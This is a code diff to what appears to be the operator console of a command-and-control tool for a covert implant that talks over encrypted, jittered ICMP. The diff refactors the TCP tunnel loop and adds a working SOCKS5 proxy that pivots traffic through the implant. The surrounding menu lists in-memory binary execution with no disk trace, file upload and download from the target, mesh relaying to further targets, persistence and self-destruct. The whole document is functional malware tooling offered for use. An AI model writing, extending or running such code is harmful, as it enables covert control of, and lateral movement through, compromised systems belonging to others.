@@ -647,53 +647,18 @@ class Console:
         _ok(f"Tunnel[{ch}] open: 127.0.0.1:{local_port} -> {dest}")
         _info("Waiting for TCP client... (Ctrl+C to close)")
 
-        ch_byte = bytes([ch])
         conn = None
         try:
             conn, addr = srv.accept()
             _ok(f"Client {addr[0]}:{addr[1]}")
-            conn.setblocking(False)
-
-            idle = 0
-            while True:
-                to_send = b''
-                try:
-                    to_send = conn.recv(FRAME_DATA_MAX - 1)
-                    if to_send == b'':
-                        break
-                except BlockingIOError:
-                    pass
-
-                fwd_data = ch_byte + to_send
-                payload = self._encrypt(build_frame(VERB_CMD_FORWARD, fwd_data))
-                reply = self._fast_send_recv(payload, timeout=3.0)
-                self._advance()
-                if reply is None:
-                    _err("No reply"); break
-                pt = self._decrypt(reply)
-                if pt is None:
-                    _err("Decrypt failed"); break
-                verb, dlen = pt[0], min(pt[1], FRAME_DATA_MAX)
-                if verb == VERB_RPL_DATA and dlen > 1:
-                    conn.sendall(pt[3:2 + dlen])
-                    idle = 0
-                elif verb == VERB_RPL_EOF:
-                    break
-                elif verb == VERB_RPL_ERR:
-                    _err("Tunnel error"); break
-                else:
-                    idle += 1
-                    if idle > 120:
-                        _info("Idle timeout"); break
-                self._jitter()
-
+            self._tunnel_relay(ch, conn)
         except socket.timeout:
             _info("No client connected (timeout)")
         except KeyboardInterrupt:
             pass
         finally:
             try:
-                p = self._encrypt(build_frame(VERB_CMD_TCLOSE, ch_byte))
+                p = self._encrypt(build_frame(VERB_CMD_TCLOSE, bytes([ch])))
                 self._fast_send_recv(p)
                 self._advance()
             except Exception:
@@ -703,6 +668,114 @@ class Console:
                 except Exception: pass
             srv.close()
             _info(f"Tunnel[{ch}] closed")
+
+    def _tunnel_relay(self, ch: int, conn: socket.socket) -> None:
+        ch_byte = bytes([ch])
+        conn.setblocking(False)
+        idle = 0
+        while True:
+            to_send = b''
+            try:
+                to_send = conn.recv(FRAME_DATA_MAX - 1)
+                if to_send == b'':
+                    break
+            except BlockingIOError:
+                pass
+            fwd_data = ch_byte + to_send
+            payload = self._encrypt(build_frame(VERB_CMD_FORWARD, fwd_data))
+            reply = self._fast_send_recv(payload, timeout=3.0)
+            self._advance()
+            if reply is None:
+                break
+            pt = self._decrypt(reply)
+            if pt is None:
+                break
+            verb, dlen = pt[0], min(pt[1], FRAME_DATA_MAX)
+            if verb == VERB_RPL_DATA and dlen > 1:
+                conn.sendall(pt[3:2 + dlen])
+                idle = 0
+            elif verb == VERB_RPL_EOF:
+                break
+            elif verb == VERB_RPL_ERR:
+                break
+            else:
+                idle += 1
+                if idle > 120:
+                    break
+            self._jitter()
+
+    def _socks5_handshake(self, conn: socket.socket) -> str | None:
+        conn.settimeout(5)
+        try:
+            hdr = conn.recv(2)
+            if len(hdr) < 2 or hdr[0] != 0x05:
+                return None
+            nmethods = hdr[1]
+            conn.recv(nmethods)
+            conn.sendall(b'\x05\x00')
+            req = conn.recv(4)
+            if len(req) < 4 or req[0] != 0x05 or req[1] != 0x01:
+                conn.sendall(b'\x05\x07\x00\x01' + b'\x00' * 6)
+                return None
+            atype = req[3]
+            if atype == 0x01:
+                raw = conn.recv(4)
+                host = socket.inet_ntoa(raw)
+            elif atype == 0x03:
+                dl = conn.recv(1)[0]
+                host = conn.recv(dl).decode()
+            else:
+                conn.sendall(b'\x05\x08\x00\x01' + b'\x00' * 6)
+                return None
+            port_raw = conn.recv(2)
+            port = struct.unpack('!H', port_raw)[0]
+            conn.sendall(b'\x05\x00\x00\x01' + b'\x00' * 4 + port_raw)
+            return f"{host}:{port}"
+        except Exception:
+            return None
+
+    def do_socks(self, local_port: int) -> None:
+        if self.mode != "fast":
+            _err("SOCKS requires fast mode"); return
+        srv = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+        srv.setsockopt(socket.SOL_SOCKET, socket.SO_REUSEADDR, 1)
+        try:
+            srv.bind(('127.0.0.1', local_port))
+        except OSError as e:
+            _err(f"Bind failed: {e}"); return
+        srv.listen(4)
+        srv.settimeout(1)
+        _ok(f"SOCKS5 proxy on 127.0.0.1:{local_port}")
+        _info("Ctrl+C to stop")
+
+        try:
+            while True:
+                try:
+                    conn, addr = srv.accept()
+                except socket.timeout:
+                    continue
+                dest = self._socks5_handshake(conn)
+                if not dest:
+                    conn.close(); continue
+                _ok(f"SOCKS5 -> {dest}")
+                ch = self._tunnel_open(dest)
+                if ch < 0:
+                    conn.close(); continue
+                try:
+                    self._tunnel_relay(ch, conn)
+                finally:
+                    try:
+                        p = self._encrypt(build_frame(VERB_CMD_TCLOSE, bytes([ch])))
+                        self._fast_send_recv(p)
+                        self._advance()
+                    except Exception:
+                        pass
+                    conn.close()
+        except KeyboardInterrupt:
+            pass
+        finally:
+            srv.close()
+            _info("SOCKS5 proxy stopped")
 
     def do_relay(self, target_ip: str) -> None:
         if self.mode != "fast":
@@ -766,9 +839,9 @@ class Console:
 
         try:
             import readline
-            CMDS = ['upload', 'download', 'memexec', 'tunnel', 'relay', 'unrelay',
-                     'sleep', 'wake', 'exit', 'quit', 'help', 'sysinfo',
-                     'selfdestruct', 'persist']
+            CMDS = ['upload', 'download', 'memexec', 'tunnel', 'socks', 'relay',
+                     'unrelay', 'sleep', 'wake', 'exit', 'quit', 'help',
+                     'sysinfo', 'selfdestruct', 'persist']
             def _completer(text, state):
                 matches = [c + ' ' for c in CMDS if c.startswith(text)]
                 return matches[state] if state < len(matches) else None
@@ -835,6 +908,15 @@ class Console:
                         self.do_tunnel(parts[1], int(parts[2]))
                     except ValueError:
                         _err("Invalid port")
+            elif cmd.startswith("socks "):
+                parts = cmd.split()
+                if len(parts) != 2:
+                    print("  Usage: socks <local_port>")
+                else:
+                    try:
+                        self.do_socks(int(parts[1]))
+                    except ValueError:
+                        _err("Invalid port")
             elif cmd.startswith("relay "):
                 parts = cmd.split()
                 if len(parts) != 2:
@@ -852,6 +934,7 @@ class Console:
                 print(f"    {C.CYN}download <remote> <local>{C.R} Download file from target")
                 print(f"    {C.CYN}memexec <local_binary>{C.R}    Execute binary in-memory (no disk)")
                 print(f"    {C.CYN}tunnel <h:p> <lport>{C.R}     TCP relay via ICMP (fast mode)")
+                print(f"    {C.CYN}socks <lport>{C.R}             SOCKS5 proxy via ICMP (proxychains)")
                 print(f"  {C.B}Mesh{C.R}")
                 print(f"    {C.CYN}relay <target_ip>{C.R}         Relay through this implant to target")
                 print(f"    {C.CYN}unrelay{C.R}                   Stop relay, return to direct control")
